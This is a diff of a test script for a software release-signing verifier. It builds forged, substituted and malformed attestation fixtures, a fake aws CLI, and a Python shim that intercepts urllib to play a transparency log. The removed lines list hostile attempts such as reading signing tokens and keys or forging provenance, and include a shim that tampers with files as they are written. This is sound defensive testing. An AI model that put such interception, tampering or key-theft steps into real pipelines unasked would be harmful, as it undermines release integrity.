+    for _sn in OLD_STEPS: _chk("co_%s_%s" % (_r, _sn), _sn, digests="digests-other.json", runner=_r)      # valid records that agree with each other, not with Build's list
 _chk("c_job", "check-arm64")
 _chk("c_scanners_otherkey", "scanners", key="other"); _chk("c_scanners_throwaway", "scanners", key="throwaway")
 _chk("c_scanners_unsigned", "scanners", signed=False)
@@ -782,43 +893,47 @@ def _cl(dirname, slots):
         os.makedirs(p("%s/%s/witness-%s" % (dirname, runner, slot)), exist_ok=True)
         shutil.copy(p(rec + ".json"), p("%s/%s/witness-%s/%s-collection.json" % (dirname, runner, slot, slot)))
         if os.path.exists(p(rec + ".rekor.json")): shutil.copy(p(rec + ".rekor.json"), p("%s/%s/witness-%s/%s-collection.rekor.json" % (dirname, runner, slot, slot)))      # its Rekor entry beside it
-AMD, ARM = CK_RUNNERS
-OK6 = {(r, s): "c_%s_%s" % (r, s) for r in CK_RUNNERS for s in CK_STEPS}
+AMD, ARM = OLD_RUNNERS
+OK1 = {(AMD, "scanners"): "c_%s_scanners" % AMD}      # the one record of the one runner
 def _cd(dirname, rel): return p("%s/%s" % (dirname, rel))
-def six(over): d = dict(OK6); d.update(over); return d      # the six records with the given slots replaced (None leaves a slot out)
-_cl("cl_ok", OK6)
-_cl("cl_missing", six({(ARM, "runtime"): None}))
-_cl("cl_missing_runner", {k: v for k, v in OK6.items() if k[0] == AMD})
-_cl("cl_extra", six({(AMD, "extra"): "c_%s_scanners" % AMD}))
-_cl("cl_extra_runner", six({("ubuntu-24.04-arm64", "scanners"): "c_%s_scanners" % ARM}))
-_cl("cl_arm64_record", six({(ARM, "arm64"): "c_%s_runtime" % ARM}))
-# group 7: the closed folder takes exactly one Rekor entries file beside each record (<step>-collection.rekor.json), and nothing else
-_cl("cl_norekor", OK6); os.remove(_cd("cl_norekor", ARM + "/witness-runtime/runtime-collection.rekor.json"))
-_cl("cl_stray", OK6); open(_cd("cl_stray", AMD + "/witness-scanners/notes.txt"), "w").write("x")
-_cl("cl_bak", OK6); shutil.copy(_cd("cl_bak", ARM + "/witness-scanners/scanners-collection.rekor.json"), _cd("cl_bak", ARM + "/witness-scanners/scanners-collection.rekor.json.bak"))
-_cl("cl_two", OK6); shutil.copy(_cd("cl_two", AMD + "/witness-scanners/scanners-collection.rekor.json"), _cd("cl_two", AMD + "/witness-scanners/other.rekor.json"))
-_cl("cl_alone", OK6); os.remove(_cd("cl_alone", ARM + "/witness-runtime/runtime-collection.json"))
-_cl("cl_sym", OK6); os.remove(_cd("cl_sym", ARM + "/witness-acceptance/acceptance-collection.rekor.json")); os.symlink(_cd("cl_sym", ARM + "/witness-scanners/scanners-collection.rekor.json"), _cd("cl_sym", ARM + "/witness-acceptance/acceptance-collection.rekor.json"))
-_cl("cl_swapped", six({(AMD, "scanners"): "c_%s_acceptance" % AMD, (AMD, "acceptance"): "c_%s_scanners" % AMD}))          # reordered: each record sits in the other's slot
-_cl("cl_dup", six({(AMD, "acceptance"): "c_%s_scanners" % AMD}))                                        # the scanners record presented twice
-_cl("cl_crossrunner", six({(ARM, "scanners"): "c_%s_scanners" % AMD}))                                  # one runner's record presented as the other runner's
-_cl("cl_subst", six({(AMD, "runtime"): "c_%s_scanners" % AMD}))                                         # a substituted record under another name
+def one(over): d = dict(OK1); d.update(over); return d      # the one record with the given slots replaced or added (None leaves a slot out)
+_cl("cl_ok", OK1)
+_cl("cl_missing", {}); os.makedirs(_cd("cl_missing", AMD))                  # the runner's folder with no record in it
+os.makedirs(p("cl_missing_runner"))                                          # no runner folder at all
+_cl("cl_extra", one({(AMD, "extra"): "c_%s_scanners" % AMD}))
+_cl("cl_extra_runner", one({("ubuntu-24.04-arm64", "scanners"): "c_%s_scanners" % ARM}))
+_cl("cl_arm64_record", one({(AMD, "arm64"): "c_%s_scanners" % ARM}))
+# REQ-REL-017-AC12: the second chip's records and the steps the release no longer runs are refused, whole or beside the one record
+_cl("cl_second_chip", {(r, s): "c_%s_%s" % (r, s) for r in OLD_RUNNERS for s in OLD_STEPS})      # the old six
+_cl("cl_second_chip_only", one({(AMD, "scanners"): None, (ARM, "scanners"): "c_%s_scanners" % ARM}))      # the arm chip's scanners record in place of the amd64 one
+_cl("cl_second_chip_beside", one({(ARM, "scanners"): "c_%s_scanners" % ARM}))                    # the arm chip's scanners record beside the amd64 one
+_cl("cl_acceptance", one({(AMD, "acceptance"): "c_%s_acceptance" % AMD}))
+_cl("cl_runtime", one({(AMD, "runtime"): "c_%s_runtime" % AMD}))
+# group 7: the closed folder takes exactly one Rekor entries file beside the record (<step>-collection.rekor.json), and nothing else
+_cl("cl_norekor", OK1); os.remove(_cd("cl_norekor", AMD + "/witness-scanners/scanners-collection.rekor.json"))
+_cl("cl_stray", OK1); open(_cd("cl_stray", AMD + "/witness-scanners/notes.txt"), "w").write("x")
+_cl("cl_bak", OK1); shutil.copy(_cd("cl_bak", AMD + "/witness-scanners/scanners-collection.rekor.json"), _cd("cl_bak", AMD + "/witness-scanners/scanners-collection.rekor.json.bak"))
+_cl("cl_two", OK1); shutil.copy(_cd("cl_two", AMD + "/witness-scanners/scanners-collection.rekor.json"), _cd("cl_two", AMD + "/witness-scanners/other.rekor.json"))
+_cl("cl_alone", OK1); os.remove(_cd("cl_alone", AMD + "/witness-scanners/scanners-collection.json"))
+_cl("cl_sym", OK1); os.remove(_cd("cl_sym", AMD + "/witness-scanners/scanners-collection.rekor.json")); os.symlink(_cd("cl_ok", AMD + "/witness-scanners/scanners-collection.rekor.json"), _cd("cl_sym", AMD + "/witness-scanners/scanners-collection.rekor.json"))
+_cl("cl_swapped", one({(AMD, "scanners"): "c_%s_acceptance" % AMD}))          # another step's record in the scanners slot
+_cl("cl_subst", one({(AMD, "scanners"): "c_%s_runtime" % AMD}))               # a substituted record under another name
+_cl("cl_dup", one({(AMD, "acceptance"): "c_%s_scanners" % AMD}))              # the scanners record presented twice (as acceptance)
 _chk("c_scanners_unsigned", "scanners", signed=False)
-_cl("cl_unverifiable", six({(ARM, "runtime"): "c_scanners_unsigned"}))
-_cl("cl_wrongjob", six({(ARM, "runtime"): "c_job"}))
+_cl("cl_unverifiable", one({(AMD, "scanners"): "c_scanners_unsigned"}))
+_cl("cl_wrongjob", one({(AMD, "scanners"): "c_job"}))
 _chk("c_scanners_otherkey", "scanners", key="other"); _chk("c_scanners_throwaway", "scanners", key="throwaway")
 _chk("c_scanners_nomat", "scanners", subj=[{"name": PRD + "check-results/scanners.json", "digest": {"sha256": "9" * 64}}], mats=[])
 _chk("c_scanners_prodonly", "scanners", subj=[{"name": PRD + "witness-build/digests.json", "digest": {"sha256": _fsha("digests.json")}}], mats=[])
 _chk("c_scanners_dupmat", "scanners", mats=[_mbody(), _mbody("digests-other.json")])
-_cl("cl_otherkey", six({(ARM, "scanners"): "c_scanners_otherkey"}))
-_cl("cl_throwaway", six({(AMD, "scanners"): "c_scanners_throwaway"}))
-_cl("cl_nomat", six({(ARM, "scanners"): "c_scanners_nomat"}))
-_cl("cl_prodonly", six({(AMD, "scanners"): "c_scanners_prodonly"}))
-_cl("cl_dupmat", six({(ARM, "scanners"): "c_scanners_dupmat"}))
-_cl("cl_alt_digests", {(r, s): "co_%s_%s" % (r, s) for r in CK_RUNNERS for s in CK_STEPS})
-_cl("cl_onebad_digests", six({(ARM, "runtime"): "co_%s_runtime" % ARM}))
+_cl("cl_otherkey", one({(AMD, "scanners"): "c_scanners_otherkey"}))
+_cl("cl_throwaway", one({(AMD, "scanners"): "c_scanners_throwaway"}))
+_cl("cl_nomat", one({(AMD, "scanners"): "c_scanners_nomat"}))
+_cl("cl_prodonly", one({(AMD, "scanners"): "c_scanners_prodonly"}))
+_cl("cl_dupmat", one({(AMD, "scanners"): "c_scanners_dupmat"}))
+_cl("cl_alt_digests", {(AMD, "scanners"): "co_%s_scanners" % AMD})
 _cl("cl_empty", {})
-_cl("cl_stray2", OK6); open(_cd("cl_stray2", ARM + "/witness-runtime/stray.json"), "w").write("{}")
+_cl("cl_stray2", OK1); open(_cd("cl_stray2", AMD + "/witness-scanners/stray.json"), "w").write("{}")
 # REQ-CHAIN-006-AC4 / REQ-CHAIN-007-AC16 (advisor Oct 12, ruling G): check-results/govulncheck.json is a PRODUCT of Check's scanners record, which carries Build's digest
 # list as its material; Release binds the file it uses to that product (bind-check), under Check's identity at the tag, as it binds items.json to Build's record
 dj("gv.json", {"config": {"scanner_name": "govulncheck", "scanner_version": "v1.7.0"}})
@@ -837,19 +952,19 @@ _gv("gv_wrongstep", step="acceptance"); _gv("gv_otherdigests", digests="digests-
 add("bi_othertag", COLL, None, stmt="v0.1", payload=_coll("build", _prods("items.json"), T2))
 add("bi_branch", COLL, None, stmt="v0.1", payload=_coll("build", _prods("items.json"), "refs/heads/main"))
 _chk("c_scanners_tag2", "scanners", ref=T2); _chk("c_scanners_branch", "scanners", ref="refs/heads/main")
-_cl("cl_tag2", six({(ARM, "scanners"): "c_scanners_tag2"})); _cl("cl_branch", six({(AMD, "scanners"): "c_scanners_branch"}))
+_cl("cl_tag2", one({(AMD, "scanners"): "c_scanners_tag2"})); _cl("cl_branch", one({(AMD, "scanners"): "c_scanners_branch"}))
 _gv("gv_tag2", ref=T2); _gv("gv_branch", ref="refs/heads/main")
 _FORGED = [{"name": MAT + "witness-build/digests.json", "digest": {"sha256": _fsha("digests.json")}}]      # the right digest as a material SUBJECT: no real record has one, nothing may read it
 _gv("gv_forged", mats=[], subj=_FORGED); _chk("c_scanners_forged", "scanners", mats=[], subj=_FORGED + [{"name": PRD + "check-results/scanners.json", "digest": {"sha256": "9" * 64}}])
-_cl("cl_forged", six({(ARM, "scanners"): "c_scanners_forged"}))
+_cl("cl_forged", one({(AMD, "scanners"): "c_scanners_forged"}))
 _MALFORMED = {"list": [], "str": "x", "entry_str": {"witness-build/digests.json": _fsha("digests.json")}, "entry_empty": {"witness-build/digests.json": {}},
               "sha_num": {"witness-build/digests.json": {"sha256": 5}}, "sha_list": {"witness-build/digests.json": {"sha256": [_fsha("digests.json")]}},
               "sha_null": {"witness-build/digests.json": {"sha256": None}}, "otherpath": {"digests.json": {"sha256": _fsha("digests.json")}}}
 for _mk, _mb in _MALFORMED.items():
-    _gv("gv_mal_" + _mk, mats=[_mb]); _chk("c_scanners_mal_" + _mk, "scanners", mats=[_mb]); _cl("cl_mal_" + _mk, six({(AMD, "scanners"): "c_scanners_mal_" + _mk}))
+    _gv("gv_mal_" + _mk, mats=[_mb]); _chk("c_scanners_mal_" + _mk, "scanners", mats=[_mb]); _cl("cl_mal_" + _mk, one({(AMD, "scanners"): "c_scanners_mal_" + _mk}))
 _gv("gv_dupmat", mats=[_mbody(), _mbody()]); _gv("gv_dupmat_other", mats=[_mbody(), _mbody("digests-other.json")])
 _gv("gv_manyfiles", mats=[_mbody(extra={".git/HEAD": {"sha256": "1" * 64}, "witness-build/items.json": {"sha256": "2" * 64}})])      # the real body names the whole working tree: other paths do not matter
-_chk("c_scanners_manyfiles", "scanners", mats=[_mbody(extra={".git/HEAD": {"sha256": "1" * 64}, "witness-build/items.json": {"sha256": "2" * 64}})]); _cl("cl_manyfiles", six({(AMD, "scanners"): "c_scanners_manyfiles"}))
+_chk("c_scanners_manyfiles", "scanners", mats=[_mbody(extra={".git/HEAD": {"sha256": "1" * 64}, "witness-build/items.json": {"sha256": "2" * 64}})]); _cl("cl_manyfiles", one({(AMD, "scanners"): "c_scanners_manyfiles"}))
 # the REAL scanners record (pinned Witness 0.12.0, test-evidence/witness-real/scanners-collection.real.txt): its payload re-signed here with the test release key; digests.json and
 # govulncheck.json are the fixture's bytes (the material body holds sha256 ac7c39b0.. for witness-build/digests.json, the product file:check-results/govulncheck.json holds the sha256 of "{}\n")
 open(p("digests-real.json"), "wb").write(b'{"image-production":"sha256:' + b"a" * 64 + b'"}\n'); open(p("gv-real.json"), "wb").write(b"{}\n")
@@ -858,49 +973,25 @@ _REALPAY = base64.b64decode("".join(_rl))
 assert _fsha("digests-real.json") == "ac7c39b0decb3685b7fadbdaaaf3d249e1901e678e60e4ec0215e8deccd8d87a" and _fsha("gv-real.json") == "ca3d163bab055381827226140568f3bef7eaac187cebd76878e0b63e9e442356"
 add("gv_real", COLL, None, stmt="v0.1", payload=_REALPAY)
 add("gv_real_other", COLL, None, stmt="v0.1", payload=_REALPAY.replace(b"ca3d163bab055381827226140568f3bef7eaac187cebd76878e0b63e9e442356", b"0" * 64))
-for _r in CK_RUNNERS:
-    for _sn in CK_STEPS: _chk("cr_%s_%s" % (_r, _sn), _sn, digests="digests-real.json", runner=_r)
-_cl("cl_real", six({(r, s): "cr_%s_%s" % (r, s) for r in CK_RUNNERS for s in CK_STEPS}) | {(AMD, "scanners"): "gv_real"})
+_cl("cl_real", {(AMD, "scanners"): "gv_real"})
 _gv("gv_nomat", mats=[]); _gv("gv_otherkey", key="other"); _gv("gv_unsigned", signed=False)
 
 # ---- cutover prep (advisor Oct 12; REQ-CHAIN-001-AC6): the rc run's records, laid out like Release's own directories ----
 # Every record is made for the release-candidate tag v0.3.0-rc1 (the identities of the policy made with --tag v0.3.0-rc1): Build's collection (digests.json and
-# items.json products), Sign's provenance with its Rekor stub, Rebuild's collection, the four Check records, and the hostile verdict's results file.
+# items.json products), Sign's provenance with its Rekor stub, Rebuild's collection, and the four Check records.
 add("rc_build", COLL, None, stmt="v0.1", payload=_coll("build", _prods("items.json"), TRC))
 _RCC = os.environ.get("RC_COMMIT") or ("f" * 40)
 def _src(commit): return {"buildDefinition": dict(slsa_ok(TRC)["buildDefinition"], resolvedDependencies=[{"uri": "git+https://github.com/fosterstack/cache@" + TRC, "digest": {"gitCommit": commit}}])}
 add("rc_sign", PROV, D, ref=TRC, predicate=_src(_RCC))
 add("rc_sign_othersrc", PROV, D, ref=TRC, predicate=_src("e" * 40))
 add("rc_sign_nosrc", PROV, D, ref=TRC, predicate={"buildDefinition": dict(slsa_ok(TRC)["buildDefinition"], resolvedDependencies=[])})
-add("rc_rebuild", COLL, None, stmt="v0.1", coll_file="digests.json", coll_name="rebuild", coll_ref=TRC)
-add("rc_rebuild_other", COLL, None, stmt="v0.1", coll_file="digests-other.json", coll_name="rebuild", coll_ref=TRC)
 for _r in CK_RUNNERS:
     for _sn in CK_STEPS: _chk("rc_c_%s_%s" % (_r, _sn), _sn, ref=TRC, runner=_r)
 _chk("rc_c_scanners_otherkey", "scanners", key="other", ref=TRC)           # a Check record signed by a key the manifest does not name
-_HF = {"mint_sign_cert": ("sign", "signature is not the manifest key's (manifest key)"), "read_sign_token": ("runner", "nothing usable"),
-       "read_sign_key": ("runner", "nothing usable"), "hand_sign_code": ("sign", "digest list is not sha256 digests (format)"),
-       "forge_provenance": ("release", "provenance signature is not the manifest key's (manifest key)")}
-def _hrow(a, **k):
-    r = {"attempt": a, "outcome": "refused", "stage": _HF[a][0], "reason": _HF[a][1], "judged_by": "verifier", "exit_code": 1}
-    r.update(k); return r
-_CTL = {"attempt": "positive_control", "outcome": "accepted", "stage": "sign", "reason": "ok", "judged_by": "verifier", "exit_code": 0}
-dj("rc-hostile.json", {"attempts": [_hrow(a) for a in _HF] + [_CTL]})
-dj("rc-hostile-accepted.json", {"attempts": [_hrow(a, outcome="accepted", exit_code=0) if a == "mint_sign_cert" else _hrow(a) for a in _HF] + [_CTL]})
-dj("rc-hostile-missing.json", {"attempts": [_hrow(a) for a in _HF if a != "read_sign_key"] + [_CTL]})
-dj("rc-hostile-exit2.json", {"attempts": [_hrow(a, exit_code=2) for a in _HF] + [_CTL]})
-dj("rc-hostile-null.json", {"attempts": [None] + [_hrow(a) for a in _HF] + [_CTL]})
-dj("rc-hostile-floatexit.json", {"attempts": [_hrow(a, exit_code=1.0) for a in _HF] + [_CTL]})
-dj("rc-hostile-floatctl.json", {"attempts": [_hrow(a) for a in _HF] + [dict(_CTL, exit_code=0.0)]})
-dj("rc-hostile-boolexit.json", {"attempts": [_hrow(a, exit_code=True) for a in _HF] + [_CTL]})
-_DC = "digest list differs from the digests Build attested (its digest does not match the record's product subject)"
-dj("rc-hostile-digestcause.json", {"attempts": [_hrow(a, reason=_DC) if a == "hand_sign_code" else _hrow(a)
-                                              for a in _HF] + [_CTL]})   # refused at the attestation check, not the format check
-dj("rc-hostile-reworded.json", {"attempts": [_hrow(a, reason=_HF[a][1] + " ") for a in _HF] + [_CTL]})      # still a green verdict, other bytes
-def rcdir(name, build="rc_build", sign="rc_sign", rebuild="rc_rebuild", hostile="rc-hostile", check=None, digests="digests.json"):
+def rcdir(name, build="rc_build", sign="rc_sign", check=None, digests="digests.json"):
     d = p(name)
     files = [("witness-build/build-collection.json", build + ".json"), ("witness-build/digests.json", digests), ("witness-build/items.json", "items.json"),
-             ("provenance/provenance.json", sign + ".json"), ("provenance/provenance.rekor.json", sign + ".rekor.json"),
-             ("witness-rebuild/rebuild-collection.json", rebuild + ".json"), ("hostile-results/hostile-results.json", hostile + ".json")]
+             ("provenance/provenance.json", sign + ".json"), ("provenance/provenance.rekor.json", sign + ".rekor.json")]
     chk = {(r, s): "rc_c_%s_%s" % (r, s) for r in CK_RUNNERS for s in CK_STEPS}
     chk.update(check or {})
     for (runner, slot), rec in chk.items():
@@ -910,29 +1001,18 @@ def rcdir(name, build="rc_build", sign="rc_sign", rebuild="rc_rebuild", hostile=
         shutil.copy(p(src), os.path.join(d, rel))
         if os.path.exists(p(src[:-5] + ".rekor.json")): shutil.copy(p(src[:-5] + ".rekor.json"), os.path.join(d, rel[:-5] + ".rekor.json"))      # the record's Rekor entry beside it
 rcdir("rc_ok")
-rcdir("rc_norekor_rebuild"); os.remove(p("rc_norekor_rebuild/witness-rebuild/rebuild-collection.rekor.json"))      # one collection loses its entries file
-rcdir("rc_norekor_check"); os.remove(p("rc_norekor_check/witness-check/ubuntu-24.04-arm/witness-runtime/runtime-collection.rekor.json"))
+rcdir("rc_norekor_check"); os.remove(p("rc_norekor_check/witness-check/ubuntu-24.04/witness-scanners/scanners-collection.rekor.json"))      # one collection loses its entries file
 rcdir("rc_badsign", sign="sign_othertag")
 rcdir("rc_othersrc", sign="rc_sign_othersrc")
 rcdir("rc_nosrc", sign="rc_sign_nosrc")
-rcdir("rc_check_missing", check={(ARM, "runtime"): None})
+rcdir("rc_check_missing", check={(AMD, "scanners"): None})
 rcdir("rc_check_otherkey", check={(AMD, "scanners"): "rc_c_scanners_otherkey"})
-_chk("rc_c_scanners_tag", "scanners", ref=T, runner=ARM)          # a Check record made at the FINAL tag, offered under the rc tag's policy
+_chk("rc_c_scanners_tag", "scanners", ref=T, runner=AMD)          # a Check record made at the FINAL tag, offered under the rc tag's policy
 add("rc_build_finalref", COLL, None, stmt="v0.1", payload=_coll("build", _prods("items.json"), T))
-rcdir("rc_check_finaltag", check={(ARM, "scanners"): "rc_c_scanners_tag"})
+rcdir("rc_check_finaltag", check={(AMD, "scanners"): "rc_c_scanners_tag"})
 rcdir("rc_build_finalref", build="rc_build_finalref")
 rcdir("rc_norekor")
 os.remove(p("rc_norekor/provenance/provenance.rekor.json"))
-rcdir("rc_rebuild_other", rebuild="rc_rebuild_other")
-rcdir("rc_hostile_accepted", hostile="rc-hostile-accepted")
-rcdir("rc_hostile_missing", hostile="rc-hostile-missing")
-rcdir("rc_hostile_reworded", hostile="rc-hostile-reworded")
-rcdir("rc_hostile_exit2", hostile="rc-hostile-exit2")
-rcdir("rc_hostile_null", hostile="rc-hostile-null")
-rcdir("rc_hostile_boolexit", hostile="rc-hostile-boolexit")
-rcdir("rc_hostile_floatexit", hostile="rc-hostile-floatexit")
-rcdir("rc_hostile_floatctl", hostile="rc-hostile-floatctl")
-rcdir("rc_hostile_digestcause", hostile="rc-hostile-digestcause")
 print("fixtures ok")
 
 PY
@@ -985,7 +1065,7 @@ PY
 #     rel.pub as PublicKey) and `kms sign` (a real signature over the digest by rel.key, or by other.key in the FAKE_BUNDLE=otherkey case); FAKE_AWS_RC fails every call but --version.
 #   - $work/shim/sitecustomize.py: the verifier's one Rekor door (urllib's opener) answers the POST with the entry of the envelope posted, signed by the run's own log key, with its inclusion proof and checkpoint
 #     (a log tree of five leaves). FAKE_BUNDLE says how it misbehaves: an answer with no entry (notlog, emptylog), a bad signed entry timestamp (badset), no inclusion proof (noproof), an entry for another statement
-#     than the one signed (swapsubj, predicate, addsubj, dry1, dry1f), openssl failing from then on (sslfail); and a bundle the verifier wrote and then finds changed (nodsse, withcert, twosigs).
+#     than the one signed (swapsubj, predicate, addsubj, dry1, dry1f), openssl failing from then on (sslfail).
 cp "$root/.github/policy/cosign-signing-config.json" "$work/cosign-signing-config.json" 2> /dev/null || echo '{"missing":true}' > "$work/cosign-signing-config.json"
 mkdir -p "$work/fakebin" "$work/shim"
 cat > "$work/fakebin/aws" <<FAKEAWS
@@ -995,7 +1075,10 @@ W = "$work"
 a = sys.argv[1:]
 open(W + "/aws-argv.log", "a").write(" ".join(a) + "\n")
 if a[:1] == ["--version"]:
-    print("aws-cli/2.39.3 Python/3.13.0 Linux/6 exe/x86_64"); sys.exit(0)
+    v = os.environ.get("FAKE_AWS_VERSION", "")
+    if v == "fail":
+        sys.stderr.write("fake aws: --version failed"); sys.exit(1)
+    print("aws-cli/" + (v or "2.39.3") + " Python/3.13.0 Linux/6 exe/x86_64"); sys.exit(0)
 if os.environ.get("FAKE_AWS_RC"):
     sys.stderr.write("An error occurred (AccessDeniedException)"); sys.exit(int(os.environ["FAKE_AWS_RC"]))
 algs = json.loads(os.environ.get("FAKE_ALGS") or '["RSASSA_PKCS1_V1_5_SHA_256"]')
@@ -1019,8 +1102,10 @@ if a[:2] == ["kms", "sign"]:
 sys.exit(3)
 FAKEAWS
 chmod +x "$work/fakebin/aws"
+# made by the test user: under sudo unshare the fake aws runs as root and would own it, so cases could not truncate it
+: > "$work/aws-argv.log"
 cat > "$work/shim/sitecustomize.py" <<'PYSHIM'
-import base64, builtins, hashlib, json, os, subprocess, sys, urllib.request
+import base64, hashlib, json, os, subprocess, sys, urllib.request
 W = os.environ.get("FAKE_WORK")
 if W:
     SSL = os.environ.get("OPENSSL", "openssl")
@@ -1068,6 +1153,9 @@ if W:
         rb = {"apiVersion": "0.0.1", "kind": "dsse", "spec": {"envelopeHash": {"algorithm": "sha256", "value": hashlib.sha256(env_text.encode()).hexdigest()},
               "payloadHash": {"algorithm": "sha256", "value": hashlib.sha256(body).hexdigest()},
               "signatures": [{"signature": env["signatures"][0]["sig"], "verifier": canon_verifier(prop["verifiers"][0])}]}}
+        if MODE == "wrongenv":      # H1: the envelopeHash is of other text
+            rb["spec"]["envelopeHash"]["value"] = hashlib.sha256(env_text.encode() + b" ").hexdigest()
+        if MODE == "noenv": del rb["spec"]["envelopeHash"]      # H1: a body with no envelopeHash
         cb = b64(json.dumps(rb, sort_keys=True, separators=(",", ":")).encode())
         rder = sh("pkey", "-pubin", "-in", W + "/rekor.pub", "-outform", "DER")
         log_id = hashlib.sha256(rder).hexdigest()
@@ -1093,30 +1181,15 @@ if W:
             return Resp(json.dumps(answer(req.data)).encode())
     urllib.request.build_opener = lambda *h: Opener()
 
-    # nodsse / withcert / twosigs: the bundle the verifier writes is changed on its way to the disk, so its read-back finds a bundle cosign-style tools could write but kms-sign never does
-    if MODE in ("nodsse", "withcert", "twosigs", "disknotlog", "diskemptylog"):
-        _open = builtins.open
-        class Tamper:
-            def __init__(self, f): self._f = f
-            def write(self, data):
-                b = json.loads(data)
-                if MODE == "nodsse": del b["dsseEnvelope"]
-                if MODE == "withcert": b["verificationMaterial"] = {"certificate": {"rawBytes": b64(b"x")}}
-                if MODE == "disknotlog": del b["verificationMaterial"]["tlogEntries"]
-                if MODE == "diskemptylog": b["verificationMaterial"]["tlogEntries"] = []
-                if MODE == "twosigs": b["dsseEnvelope"]["signatures"].append(dict(b["dsseEnvelope"]["signatures"][0]))
-                return self._f.write((json.dumps(b) + "\n").encode())
-            def __enter__(self): self._f.__enter__(); return self
-            def __exit__(self, *a): return self._f.__exit__(*a)
-            def __getattr__(self, k): return getattr(self._f, k)
-        def tamper_open(file, mode="r", *a, **k):
-            f = _open(file, mode, *a, **k)
-            return Tamper(f) if mode == "xb" and str(file).endswith(".bundle.json") else f
-        builtins.open = tamper_open
 PYSHIM
 # KA-0: sign asks the aws CLI (GetPublicKey only) which algorithms the release key lists before KMS is asked to sign
-# sign refuses a GITHUB_SHA that is not 40-hex and a GITHUB_RUN_ID that is not digits, so every case that signs runs with GitHub's own two variables set (the R1a cases below override them)
+# sign refuses a RELEASE_COMMIT that is not 40-hex and a GITHUB_RUN_ID that is not digits, so every case that signs runs
+# with GitHub's own two variables set (the R1a cases below override them)
 export GITHUB_SHA=0123456789abcdef0123456789abcdef01234567 GITHUB_RUN_ID=424242
+# the commit a record names and the tag a policy is made for come from RELEASE_COMMIT and RELEASE_TAG; GITHUB_SHA is
+# kept valid
+# and equal, to show nothing reads it any more only where a case sets it to another value
+export RELEASE_COMMIT=0123456789abcdef0123456789abcdef01234567 RELEASE_TAG=v0.3.0
 PY3=$(command -v python3)
 MARK="$work/.start-marker"; : > "$MARK"
 : > "$work/kmssign-all.log"; SIGNS_OK=0; LEAKS=0
@@ -1131,8 +1204,10 @@ run() { : > "$work/kmssign-argv.log"; local rc=0 pk=()
   "${netcut[@]+"${netcut[@]}"}" env PATH="$work/fakebin:$PATH" GITHUB_REF="${GITHUB_REF:-}" GITHUB_EVENT_NAME="${GITHUB_EVENT_NAME:-}" \
     GITHUB_WORKFLOW_REF="${GITHUB_WORKFLOW_REF-fosterstack/cache/.github/workflows/release.yml@${GITHUB_REF:-refs/tags/v0.3.0}}" \
     ${SSL_CERT_FILE:+SSL_CERT_FILE=$SSL_CERT_FILE} ${SSL_CERT_DIR:+SSL_CERT_DIR=$SSL_CERT_DIR} \
-    ${GITHUB_SHA:+GITHUB_SHA=$GITHUB_SHA} ${GITHUB_RUN_ID:+GITHUB_RUN_ID=$GITHUB_RUN_ID} ${GITHUB_SERVER_URL:+GITHUB_SERVER_URL=$GITHUB_SERVER_URL} \
-    ${RELEASE_KMS_KEY_REF:+RELEASE_KMS_KEY_REF=$RELEASE_KMS_KEY_REF} ${FAKE_BUNDLE:+FAKE_BUNDLE=$FAKE_BUNDLE} ${FAKE_ALGS:+FAKE_ALGS=$FAKE_ALGS} ${FAKE_AWS_RC:+FAKE_AWS_RC=$FAKE_AWS_RC} ${FAKE_SIGN_EXTRA:+FAKE_SIGN_EXTRA=$FAKE_SIGN_EXTRA} ${FAKE_GPK_EXTRA:+FAKE_GPK_EXTRA=$FAKE_GPK_EXTRA} FAKE_WORK="$work" PYTHONPATH="$work/shim${PYTHONPATH:+:$PYTHONPATH}" \
+    ${GITHUB_SHA:+GITHUB_SHA=$GITHUB_SHA} ${RELEASE_COMMIT:+RELEASE_COMMIT=$RELEASE_COMMIT} \
+      ${RELEASE_TAG:+RELEASE_TAG=$RELEASE_TAG} ${GITHUB_RUN_ID:+GITHUB_RUN_ID=$GITHUB_RUN_ID} \
+      ${GITHUB_SERVER_URL:+GITHUB_SERVER_URL=$GITHUB_SERVER_URL} \
+    ${RELEASE_KMS_KEY_REF:+RELEASE_KMS_KEY_REF=$RELEASE_KMS_KEY_REF} ${FAKE_BUNDLE:+FAKE_BUNDLE=$FAKE_BUNDLE} ${FAKE_ALGS:+FAKE_ALGS=$FAKE_ALGS} ${FAKE_AWS_RC:+FAKE_AWS_RC=$FAKE_AWS_RC} ${FAKE_AWS_VERSION:+FAKE_AWS_VERSION=$FAKE_AWS_VERSION} ${FAKE_SIGN_EXTRA:+FAKE_SIGN_EXTRA=$FAKE_SIGN_EXTRA} ${FAKE_GPK_EXTRA:+FAKE_GPK_EXTRA=$FAKE_GPK_EXTRA} FAKE_WORK="$work" PYTHONPATH="$work/shim${PYTHONPATH:+:$PYTHONPATH}" \
     ACTIONS_ID_TOKEN_REQUEST_TOKEN="$SENT_TOK" ACTIONS_ID_TOKEN_REQUEST_URL="https://token.invalid/$SENT_URL" COSIGN_IDENTITY_TOKEN="$SENT_CIT" \
     AWS_SECRET_ACCESS_KEY="$SENT_AWS" \
     "$PY3" "$cvr" "$@" ${pk[@]+"${pk[@]}"} 2> "$work/err" > "$work/out" || rc=$?
@@ -1164,20 +1239,51 @@ expect_refuse() { local l=$1 w=$2 x=; shift 2; local rc=0 miss=0 l1 st reason; r
   else miss=1; fi
   if [ "$rc" = 1 ] && [ "$miss" = 0 ] && ! crashed && { [ "${1:-}" != sign ] || [ ! -s "$work/kmssign-argv.log" ]; }; then ok "$l"
   else bad "$l (exit $rc, wanted 1 with first line 'refused at <stage>: ...' and '$w'; KMS Sign asked: $([ -s "$work/kmssign-argv.log" ] && echo YES || echo no); $(head -c 200 "$work/err" | tr '\n' ' '))"; fi; }
+# polcheck FILE KEY=JSON...: the policy has these values (stages compared sorted), is no dry run, holds a 64-hex key id
+polcheck() {
+  python3 -c '
+import json, sys
+p = json.load(open(sys.argv[1]))
+want = dict(a.split("=", 1) for a in sys.argv[2:])
+same = all(sorted(p.get(k)) == sorted(json.loads(v)) if k == "stages" else p.get(k) == json.loads(v)
+           for k, v in want.items())
+sys.exit(0 if same and "dry_run" not in p and len(p["release_key"]["key_id"]) == 64 else 1)' "$@"
+}
 mkpol() { run policy make --template "${2:-$work}/template.json" --tag v0.3.0 --out "$work/$1"; }
 V() { echo --policy "$work/policy.json"; }
 rec() { echo --record "$work/$1.json"; }
 ST() { local cur=$1 prev=$2; shift 2; echo stage-start --stage "$cur" --previous "$prev" --policy "$work/policy.json" "$@"; }
 
 # ---- REQ-CHAIN-002-AC2: the per-tag policy, made from the template and the key manifest -----------------------------
